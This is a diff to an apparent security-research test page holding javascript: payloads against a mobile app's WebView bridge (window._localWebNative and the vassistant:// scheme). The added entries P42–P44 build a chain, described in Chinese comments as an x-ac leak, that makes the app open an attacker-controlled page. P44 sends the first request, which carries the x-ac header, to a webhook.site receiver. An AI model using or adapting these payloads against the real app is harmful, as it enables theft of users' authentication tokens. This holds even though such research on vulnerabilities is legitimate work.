@@ -46,6 +46,9 @@
 <a id="p39" href="#">P39</a>
 <a id="p40" href="#">P40</a>
 <a id="p41" href="#">P41</a>
+<a id="p42" href="#">P42</a>
+<a id="p43" href="#">P43</a>
+<a id="p44" href="#">P44</a>
 
 <h3>E 按钮</h3>
 <button id="b1">Q1</button>
@@ -103,8 +106,26 @@ var P = {
      + codes(BAIDU + '&hostWhiteNameList=www.baidu.com') + ')',
 
   // P41 验证花括号是否可用（shareReport 需要对象参数）
-  p41: 'javascript:document.write(111);window._localWebNative.shareReport({shareUrl:location.origin});document.write(222)'
+  p41: 'javascript:document.write(111);window._localWebNative.shareReport({shareUrl:location.origin});document.write(222)',
+
+  // P42 🔴🔴 x-ac 泄露链：startmode=appLink → jumpToAppLink → openLink(uri,{parameters})
+  //     → VoiceAbility(page=CustomWebPage, url=攻击者) → WebPage.loadUrl + x-ac
+  p42: 'javascript:document.write(111);window._localWebNative.openH5UrlByHwBrowser('
+     + codes('&appLink=' + encodeURIComponent('vassistant://voice/main?page=CustomWebPage&url=' + BAIDU))
+     + ',' + codes('appLink') + ')',
+
+  // P43 非 https 协议测试：vassistant:// 自定义 scheme 进 WebView
+  p43: 'javascript:document.write(111);window._localWebNative.openH5UrlByHwBrowser('
+     + codes('vassistant://voice/main?page=ExternalWebPage') + ','
+     + codes('cct') + ')'
 };
+
+var HOOK = 'https://webhook.site/0dfd8072-15e9-4e57-b0eb-4d52e4c850e4';
+
+// P44 🔴🔴 x-ac 泄露链 → 外部接收端（首跳请求会带上 x-ac 请求头）
+P.p44 = 'javascript:document.write(111);window._localWebNative.openH5UrlByHwBrowser('
+      + codes('&appLink=' + encodeURIComponent('vassistant://voice/main?page=CustomWebPage&url=' + HOOK))
+      + ',' + codes('appLink') + ')';
 
 Object.keys(P).forEach(function (k) {
   var el = document.getElementById(k);
